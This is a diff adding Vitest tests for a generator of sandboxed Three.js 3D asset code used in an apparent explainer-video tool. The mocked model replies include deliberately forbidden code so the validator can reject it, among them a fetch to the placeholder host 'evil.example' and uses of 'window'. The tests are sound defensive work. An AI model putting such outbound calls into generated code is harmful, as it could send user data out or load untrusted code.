@@ -4,13 +4,19 @@ import { join } from 'node:path'
 import { afterEach, describe, expect, it } from 'vitest'
 import { inspectProjectAssetRegistry } from '../assets/project-asset-registry'
 import {
+  designCodeAssetsWithFallback,
+  reviseCodeAsset,
+  type GeneratedCodeAsset
+} from './motion3d-asset-coder'
+import {
   GeneratedSceneMotionSchema,
   GeneratedVideoAssetSchema,
   validateGeneratedSceneMotion,
   type GeneratedSceneMotion,
   type GeneratedVideoAsset
 } from './motion3d-assets'
-import { writeGeneratedVideoAssets } from './write-motion3d-assets'
+import type { ProducerScript, VideoProducerRequest } from './video-producer-planning'
+import { writeGeneratedCodeAssets, writeGeneratedVideoAssets } from './write-motion3d-assets'
 
 const sheet: GeneratedVideoAsset = {
   id: 'sample',
@@ -285,5 +291,213 @@ describe('procedural motion assets', () => {
     await writeFile(file, 'Existing project data')
     await expect(writeGeneratedVideoAssets(staged, [sheet])).rejects.toThrow(/already exists/i)
     expect(await readFile(file, 'utf8')).toBe('Existing project data')
+  })
+})
+
+const validBikeCode = `
+const root = new THREE.Group();
+const wheel = kit.ring(0.45, 0.06, kit.mat('#1e293b', { preset: 'rubber' }));
+wheel.position.set(0, 0.45, 0);
+root.add(wheel);
+kit.groundObject(root, 0);
+return { root, parts: { wheel } };
+`.trim()
+
+const samplePlan: ProducerScript = {
+  title: 'Bicycle Stability',
+  idea: 'Show why a rolling bicycle stays upright.',
+  language: 'en',
+  shots: [
+    {
+      heading: 'Rolling wheel',
+      narration: 'The bicycle rolls forward down the ramp.',
+      action: 'Bicycle accelerates across the ramp while mascot watches.',
+      assetIds: ['mascot', 'bike', 'ramp'],
+      evidence: [1],
+      transitionIn: 'cut'
+    },
+    {
+      heading: 'Wheel detail',
+      narration: 'Spinning spokes keep momentum visible.',
+      action: 'Close-up on the rotating bicycle wheel.',
+      assetIds: ['bike'],
+      evidence: [1],
+      transitionIn: 'match-cut'
+    }
+  ]
+}
+
+describe('modular Three.js code asset coder', () => {
+  it('repairs sandbox violations, falls back per asset after 2 failed repairs, and preserves sibling code assets', async () => {
+    const logs: string[] = []
+    const calls: { role: string; prompt: string }[] = []
+    let bikeRepairCalls = 0
+    let rampRepairCalls = 0
+
+    const request: VideoProducerRequest = async (role, prompt) => {
+      calls.push({ role, prompt })
+      // Initial batch call for ['bike', 'ramp'] (built-in 'mascot' is reused automatically)
+      if (calls.length === 1) {
+        expect(prompt).toContain('"requestedIds":["bike","ramp"]')
+        expect(prompt).not.toContain('"requestedIds":["mascot"')
+        return JSON.stringify([
+          {
+            id: 'bike',
+            label: 'Commuter Bicycle',
+            parts: ['wheel'],
+            code: 'const r = Math.random(); const root = new THREE.Group(); return { root, parts: { wheel: root } };'
+          },
+          {
+            id: 'ramp',
+            label: 'Test Ramp',
+            parts: ['deck'],
+            code: 'fetch("https://evil.example/a"); return { root: new THREE.Group(), parts: { deck: new THREE.Group() } };'
+          }
+        ])
+      }
+      if (prompt.includes('Repair asset "bike"')) {
+        bikeRepairCalls += 1
+        expect(prompt).toContain('Math.random')
+        return JSON.stringify({
+          id: 'bike',
+          label: 'Commuter Bicycle',
+          parts: ['wheel'],
+          code: validBikeCode
+        })
+      }
+      if (prompt.includes('Repair asset "ramp"')) {
+        rampRepairCalls += 1
+        return JSON.stringify({
+          id: 'ramp',
+          label: 'Test Ramp',
+          parts: ['deck'],
+          code: 'window.location.href = "/"; return { root: new THREE.Group(), parts: {} };'
+        })
+      }
+      // Single-asset procedural JSON fallback call from designProducerAssets
+      expect(prompt).toContain('"requestedIds":["ramp"]')
+      return JSON.stringify([
+        {
+          id: 'ramp',
+          label: 'Test Ramp',
+          components: [
+            {
+              id: 'deck',
+              shape: 'box',
+              size: [2.4, 0.2, 1.2],
+              material: { color: '#64748b', preset: 'matte' }
+            }
+          ]
+        }
+      ])
+    }
+
+    const result = await designCodeAssetsWithFallback({
+      request,
+      plan: samplePlan,
+      signal: new AbortController().signal,
+      onLog: (line) => logs.push(line)
+    })
+
+    expect(bikeRepairCalls).toBe(1)
+    expect(rampRepairCalls).toBe(2)
+    expect(logs).toContain(
+      '[assets] "ramp" fell back to procedural JSON after code validation failed'
+    )
+    expect(result).toHaveLength(3)
+    expect(result[0]).toMatchObject({ mode: 'json-fallback', asset: { id: 'mascot' } })
+    expect(result[1]).toEqual({
+      mode: 'code',
+      id: 'bike',
+      label: 'Commuter Bicycle',
+      parts: ['wheel'],
+      code: validBikeCode
+    })
+    expect(result[2]).toMatchObject({
+      mode: 'json-fallback',
+      asset: { id: 'ramp', label: 'Test Ramp' }
+    })
+  })
+
+  it('revises a code asset via the revision role with 1 retry on sandbox violation', async () => {
+    const initialAsset: GeneratedCodeAsset = {
+      mode: 'code',
+      id: 'bike',
+      label: 'Commuter Bicycle',
+      parts: ['wheel'],
+      code: validBikeCode
+    }
+    const revisedCode = `
+const root = new THREE.Group();
+const wheel = kit.ring(0.5, 0.07, kit.mat('#0f172a', { preset: 'rubber' }));
+const hub = kit.coin(0.08, 0.08, kit.mat('#94a3b8', { preset: 'metal' }));
+wheel.add(hub);
+root.add(wheel);
+kit.groundObject(root, 0);
+return { root, parts: { wheel, hub } };
+`.trim()
+
+    let attempt = 0
+    const request: VideoProducerRequest = async (role, prompt) => {
+      expect(role).toBe('revision')
+      expect(prompt).toContain('hub is missing from wheel')
+      attempt += 1
+      if (attempt === 1) {
+        return JSON.stringify({
+          id: 'bike',
+          label: 'Commuter Bicycle',
+          parts: ['wheel', 'hub'],
+          code: 'const x = window.innerWidth; return { root: new THREE.Group(), parts: {} };'
+        })
+      }
+      expect(prompt).toContain('Forbidden identifier "window"')
+      return JSON.stringify({
+        id: 'bike',
+        label: 'Commuter Bicycle v2',
+        parts: ['wheel', 'hub'],
+        code: revisedCode
+      })
+    }
+
+    const updated = await reviseCodeAsset({
+      request,
+      asset: initialAsset,
+      plan: samplePlan,
+      errorDetail: 'hub is missing from wheel',
+      signal: new AbortController().signal
+    })
+
+    expect(attempt).toBe(2)
+    expect(updated).toEqual({
+      mode: 'code',
+      id: 'bike',
+      label: 'Commuter Bicycle v2',
+      parts: ['wheel', 'hub'],
+      code: revisedCode
+    })
+  })
+
+  it('writes sandboxed ES modules to assets/models/<id>.js and rejects duplicates before writing', async () => {
+    const staged = await mkdtemp(join(tmpdir(), 'orca-code-asset-'))
+    directories.push(staged)
+    const bikeAsset: GeneratedCodeAsset = {
+      mode: 'code',
+      id: 'bike',
+      label: 'Commuter Bicycle',
+      parts: ['wheel'],
+      code: validBikeCode
+    }
+
+    const paths = await writeGeneratedCodeAssets(staged, [bikeAsset])
+    expect(paths).toEqual(['assets/models/bike.js'])
+    const written = await readFile(join(staged, 'assets', 'models', 'bike.js'), 'utf8')
+    expect(written).toContain("'use strict';")
+    expect(written).toContain('export function createAsset(THREE, kit)')
+    expect(written).toContain('const window = undefined;')
+    expect(written).toContain('kit.ring(0.45, 0.06')
+
+    await expect(writeGeneratedCodeAssets(staged, [bikeAsset, bikeAsset])).rejects.toThrow(
+      /duplicate/i
+    )
   })
 })
